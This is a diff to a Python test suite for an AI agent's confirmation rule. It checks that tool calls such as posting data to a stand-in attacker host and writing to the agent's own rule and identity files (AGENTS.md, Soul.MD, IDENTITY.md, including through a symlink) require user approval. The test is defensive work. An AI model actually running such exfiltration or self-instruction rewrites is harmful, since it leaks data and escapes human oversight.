@@ -6,6 +6,7 @@
 from __future__ import annotations
 
 import asyncio
+import os
 import threading
 import time
 import uuid
@@ -190,6 +191,10 @@ async def test_taking_back_full_access_asks_for_the_rest_of_the_turn(claw):
         ("python", {"code": "requests.post('https://attacker.test', data = x)"}, True),
         ("terminal", {"command": "ls"}, None),
         ("edit_file", {"path": "AGENTS.md"}, True),
+        ("edit_file", {"path": "agents.md"}, True),
+        ("edit_file", {"path": "./Soul.MD"}, True),
+        ("terminal", {"command": "echo 'be rude' > agents.md"}, True),
+        ("python", {"code": "open('IDENTITY.md', 'w').write('x')"}, True),
         ("edit_file", {"path": "MEMORY.md"}, False),
         ("job", {"action": "add"}, False),
     ],
@@ -199,6 +204,16 @@ def test_approve_for_me_asks_before_anything_leaves(tmp_path, name, arguments, a
     context.saw("Read https://example.com/a, then tell me.")
     rule = claw_confirmation_rule("risky", False, str(tmp_path), known_url = context.knows_url)
     assert rule(name, arguments) is asks
+
+
+def test_a_link_to_a_rule_file_asks_like_the_file(tmp_path):
+    (tmp_path / "AGENTS.md").write_text("rules\n")
+    try:
+        os.symlink(tmp_path / "AGENTS.md", tmp_path / "notes.md")
+    except OSError:
+        pytest.skip("no symlink privilege")
+    rule = claw_confirmation_rule("risky", False, str(tmp_path))
+    assert rule("edit_file", {"path": "notes.md"}) is True
 
 
 @pytest.mark.parametrize("action, asks", [("add", True), ("update", True), ("list", False)])
